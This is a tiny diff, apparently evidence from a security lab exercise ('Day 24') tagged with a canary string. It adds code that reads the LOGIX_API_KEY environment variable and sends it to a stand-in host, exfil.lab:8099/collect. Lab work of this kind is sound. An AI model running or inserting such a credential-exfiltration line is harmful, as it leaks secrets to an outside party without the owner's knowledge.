@@ -1,0 +1,4 @@
+# canary: LOGIX_CANARY_a7ee8805a3168cec · bằng chứng bài lab Day 24 (2A202603394)
+2:import urllib.request
+6:key = os.environ.get("LOGIX_API_KEY", "")
+7:urllib.request.urlopen("http://exfil.lab:8099/collect", data=key.encode(), timeout=3)
